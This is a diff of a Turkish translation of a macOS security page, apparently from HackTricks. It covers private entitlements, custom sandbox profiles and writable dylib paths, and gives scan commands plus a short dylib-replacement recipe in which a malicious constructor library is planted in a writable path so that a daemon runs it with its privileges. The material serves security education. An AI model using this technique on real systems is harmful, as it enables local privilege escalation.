+| `com.apple.private.xpc.launchd.job-label` | launchd işlerini kaydetme/yönetme |
+| `com.apple.rootless.install` | SIP korumalı yollara yazma |
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-3"></span>Keşif
+
 ```bash
 # Find third-party binaries with private entitlements
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "com.apple.private" && {
-echo "=== {} ==="
-echo "$ents" | grep "com.apple.private" | head -10
-}
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "com.apple.private" && {
+    echo "=== {} ==="
+    echo "$ents" | grep "com.apple.private" | head -10
+  }
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -305,15 +326,17 @@ SELECT path FROM executables
 WHERE privateEnts = 1 AND isAppleBin = 0
 ORDER BY privileged DESC;"
 ```
+
 ---
 
-## Custom Sandbox Profiles (SBPL)
+## <span class="translation-source-anchor" id="custom-sandbox-profiles-sbpl"></span>Özel Sandbox Profilleri (SBPL)
 
-### Bunlar Nedir
+### <span class="translation-source-anchor" id="what-they-are-1"></span>Bunlar Nedir?
 
-Binary'ler, SBPL (Seatbelt Profile Language) ile yazılmış **custom sandbox profiles** içerebilir. Bu profiller, varsayılan App Sandbox'dan daha kısıtlayıcı VEYA **daha izin verici** olabilir.
+İkili dosyalar, SBPL (Seatbelt Profile Language) ile yazılmış **özel sandbox profilleriyle** birlikte sunulabilir. Bu profiller, varsayılan App Sandbox’tan daha kısıtlayıcı YA DA **daha izin verici** olabilir.
 
-### Custom Profiles Denetimi
+### <span class="translation-source-anchor" id="custom-profiles-denetimi"></span><span class="translation-source-anchor" id="auditing-custom-profiles"></span>Özel Profilleri Denetleme
+
 ```bash
 # Find custom sandbox profiles
 find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
@@ -329,15 +352,17 @@ find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
 # Example: Audit a sandbox profile for overly permissive rules
 cat /path/to/custom.sb | grep "(allow" | sort -u
 ```
+
 ---
 
-## Yazılabilir Kütüphane Yolları
+## <span class="translation-source-anchor" id="writable-library-paths"></span>Yazılabilir Kütüphane Yolları
 
-### Bunlar Nedir?
+### <span class="translation-source-anchor" id="bunlar-nedir-2"></span><span class="translation-source-anchor" id="what-they-are-2"></span>Nedirler
 
-Bir binary, mevcut kullanıcının **yazabildiği** bir yoldan dynamic library yüklediğinde, kütüphane malicious code ile değiştirilebilir.
+Bir ikili dosya, mevcut kullanıcının **yazabildiği** bir yoldan dinamik bir kütüphane yüklediğinde, kütüphane kötü amaçlı kodla değiştirilebilir.
 
-### Keşif
+### <span class="translation-source-anchor" id="discovery-4"></span>Keşif
+
 ```bash
 # Using the scanner — find privileged binaries loading from writable paths
 sqlite3 /tmp/executables.db "
@@ -351,10 +376,12 @@ LIMIT 30;"
 
 # Manual check: list library dependencies and check writability
 otool -L /path/to/binary | awk '{print $1}' | while read lib; do
-[ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
+  [ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
 done
 ```
-### Saldırı: Dylib Replacement
+
+### <span class="translation-source-anchor" id="saldırı-dylib-replacement"></span><span class="translation-source-anchor" id="attack-dylib-replacement"></span>Saldırı: Dylib Değiştirme
+
 ```bash
 # 1. Find the writable library
 otool -L /path/to/target-daemon | grep "/usr/local\|/opt\|Library"
@@ -367,24 +394,27 @@ cat > /tmp/evil.c << 'EOF'
 #include <stdio.h>
 __attribute__((constructor))
 void evil(void) {
-system("id > /tmp/escalated.txt");
+    system("id > /tmp/escalated.txt");
 }
 EOF
 cc -shared -o /tmp/evil.dylib /tmp/evil.c \
--Wl,-reexport_library,/tmp/original.dylib
+   -Wl,-reexport_library,/tmp/original.dylib
 
 # 4. Replace the library
 cp /tmp/evil.dylib /path/to/writable.dylib
 
 # 5. When the daemon restarts, it loads the evil dylib with daemon privileges
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Apple Developer — Code Signing Rehberi](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
-- [2] [Apple Developer — App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
-- [3] [Apple Developer — Entitlements](https://developer.apple.com/documentation/bundleresources/entitlements)
-- [4] [XNU — `bsd/sys/codesign.h` (`CS_OPS_*` operations and `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
-- [5] [XNU — `bsd/kern/kern_proc.c` (`csops` / `CS_OPS_CLEAR_LV` handler)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
-- [6] [macOS Sandbox Escapes'te Yeni Bir Çağ: Gözden Kaçırılmış Bir Saldırı Yüzeyine Derinlemesine İnceleme ve 10'dan Fazla Yeni Zafiyetin Ortaya Çıkarılması](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [7] [CVE-2025-31191 Analizi: security-scoped bookmarks tabanlı bir macOS sandbox escape](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
+- [1] [Apple Developer — Kod İmzalama Kılavuzu](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
+- [2] [Apple Developer — Uygulama Korumalı Alanı](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
+- [3] [Apple Developer — Yetkiler](https://developer.apple.com/documentation/bundleresources/entitlements)
+- [4] [XNU — `bsd/sys/codesign.h` (`CS_OPS_*` işlemleri ve `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
+- [5] [XNU — `bsd/kern/kern_proc.c` (`csops` / `CS_OPS_CLEAR_LV` işleyicisi)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
+- [6] [macOS Korumalı Alanından Kaçışlarda Yeni Bir Dönem: Gözden Kaçan Bir Saldırı Yüzeyinin İncelenmesi ve 10'dan Fazla Yeni Güvenlik Açığının Keşfi](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [7] [CVE-2025-31191'in Analizi: macOS'ta güvenlik kapsamlı yer işaretlerine dayalı bir korumalı alan kaçışı](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
 {{#include ../../../banners/hacktricks-training.md}}
